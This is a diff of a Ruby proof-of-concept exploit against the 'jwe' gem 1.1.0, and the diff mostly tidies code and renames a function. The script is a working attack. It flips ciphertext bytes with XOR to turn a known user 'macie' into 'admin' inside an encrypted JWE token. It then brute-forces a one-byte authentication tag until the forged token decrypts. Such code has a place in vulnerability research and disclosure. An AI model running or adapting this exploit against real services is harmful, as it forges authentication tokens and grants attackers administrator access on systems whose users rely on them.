@@ -1,8 +1,6 @@
 gem 'jwe', '1.1.0'
 require 'jwe'
-require 'openssl'
 require 'base64'
-require 'json'
 
 def split_jwe(jwe_token)
     parts = jwe_token.split('.')
@@ -20,7 +18,7 @@ def split_jwe(jwe_token)
     }
 end
 
-def buffer_xor(buf1, buf2)
+def xor(buf1, buf2)
     buf1.bytes.zip(buf2.bytes).map { |a, b| (a ^ b).chr }.join
 end
 
@@ -31,20 +29,12 @@ puts jwetoken
 
 parts = split_jwe(jwetoken)
 parts.each { |k,v| puts "  #{k}: #{v}" }
-protected_header = parts[:protected]
-iv = parts[:iv]
-encrypted_key = parts[:encrypted_key]
 ciphertext = parts[:ciphertext]
-tag = parts[:tag]
 puts ciphertext
 
 # Let's say we know part of the data and ciphertext
 # Lets say we want to make the user as admin. We need a known user for this "macie", so we can use it to forge the jwe token
 # So we need to modify it from {user: macie} to {user: admin}
-
-expected_index_username = '{user: '.length
-username_length = "macie".length
-expected_index_username_end = expected_index_username + username_length
 
 encrypted_prefix = ciphertext[0...10]  # this is till {user:
 encrypted_username = ciphertext[10...15] # this is for macie --> 5 bytes
@@ -55,8 +45,8 @@ puts encrypted_username
 puts encrypted_suffix
 
 # Substitute known username "macie" with "admin" in the encrypted text
-username_xor = buffer_xor("macie", "admin")
-forged_username = buffer_xor(encrypted_username, username_xor)
+username_xor = xor("macie", "admin")
+forged_username = xor(encrypted_username, username_xor)
 forged_ciphertext = encrypted_prefix + forged_username + encrypted_suffix
 
 puts forged_ciphertext
@@ -65,7 +55,6 @@ puts forged_ciphertext.bytesize
 puts ciphertext.bytesize
 
 # Now we brute for the auth tag for this
-# only a single byte needed
 (0..255).each do |byte|
     single_byte_tag = [byte].pack('C')
     crafted_jwe = [
@@ -79,7 +68,7 @@ puts ciphertext.bytesize
     begin
         decrypted = JWE.decrypt(crafted_jwe, key)
         puts "Found working single-byte tag: 0x#{byte.to_s(16)}"
-        puts "Decrypted payload: #{decrypted}"
+        puts "Decrypted message: #{decrypted}"
         break
     rescue
     end
